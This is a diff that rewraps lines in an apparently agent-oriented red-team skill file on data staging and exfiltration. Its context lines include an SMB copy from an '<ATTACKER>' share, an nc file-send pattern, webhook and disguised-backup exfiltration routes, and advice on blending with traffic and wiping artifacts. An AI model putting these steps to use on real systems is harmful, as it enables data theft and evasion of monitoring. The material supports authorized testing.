@@ -7,7 +7,10 @@ description: "Data staging and exfiltration techniques for authorized red team a
 
 > Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.
 
-Move tools in and loot out during authorized engagements. Minimize size, encrypt when required by ROE, prefer channels that blend with normal egress. **Never exfiltrate real customer data to personal infrastructure outside the engagement contract.**
+Move tools in and loot out during authorized engagements. Minimize size, encrypt
+when required by ROE, prefer channels that blend with normal egress. **Never
+exfiltrate real customer data to personal infrastructure outside the engagement
+contract.**
 
 ## Quick Workflow
 
@@ -31,7 +34,8 @@ Compress-Archive -Path C:\Users\Public\stage\* -DestinationPath C:\Users\Public\
 certutil -hashfile C:\Users\Public\loot.zip SHA256
 ```
 
-Prefer world-writable staging that looks mundane (`/dev/shm`, `C:\Users\Public`, `C:\ProgramData`) then wipe.
+Prefer world-writable staging that looks mundane (`/dev/shm`, `C:\Users\Public`,
+`C:\ProgramData`) then wipe.
 
 ---
 
@@ -90,7 +94,8 @@ impacket-smbserver share . -smb2support
 copy \\<ATTACKER>\share\loot.zip .
 ```
 
-FTP/`nc` raw pipes work in flat labs; avoid on monitored networks unless ROE expects detection testing.
+FTP/`nc` raw pipes work in flat labs; avoid on monitored networks unless ROE
+expects detection testing.
 
 ```bash
 # nc file send
@@ -114,13 +119,16 @@ Use only when TCP/HTTPS is blocked and covert channels are in scope.
 
 ## SaaS / LOTS / webhooks
 
-[LOTS Project](https://lots-project.com/) lists Living-Off-Trusted-Sites domains commonly allowlisted.
+[LOTS Project](https://lots-project.com/) lists Living-Off-Trusted-Sites domains
+commonly allowlisted.
 
 Patterns:
 
 - HTTPS POST to Discord/Slack/Teams webhooks (JSON + multipart file)
-- Upload to attacker-controlled object storage that mimics backup vendor domains (still must be engagement-owned)
-- Rclone to S3/B2/WebDAV labeled like legitimate backup jobs (purple-team / detection tests)
+- Upload to attacker-controlled object storage that mimics backup vendor domains
+  (still must be engagement-owned)
+- Rclone to S3/B2/WebDAV labeled like legitimate backup jobs (purple-team /
+  detection tests)
 
 Webhook sketch (authorized lab webhook only):
 
@@ -137,7 +145,8 @@ Do not paste real production webhook URLs into skills or tickets.
 
 - Encrypt loot at rest on disk before transfer when required
 - Prefer HTTPS:443 to approved C2/drop over odd high ports
-- Match User-Agent / BITS job names to environment norms during detection assessments
+- Match User-Agent / BITS job names to environment norms during detection
+  assessments
 - Cap volume; sample evidence rather than full disk dumps unless scoped
 - Wipe `/tmp`, Public staging, certutil cache artifacts
 
@@ -161,4 +170,5 @@ Do not paste real production webhook URLs into skills or tickets.
 - HackTricks: `generic-hacking/exfiltration.md`
 - LOTS Project — <https://lots-project.com/>
 - MITRE ATT&CK: T1041, T1048, T1567, T1020
-- Related: `offensive-tunneling`, `offensive-reverse-shells`, `offensive-advanced-redteam`, `offensive-reporting`
+- Related: `offensive-tunneling`, `offensive-reverse-shells`,
+  `offensive-advanced-redteam`, `offensive-reporting`
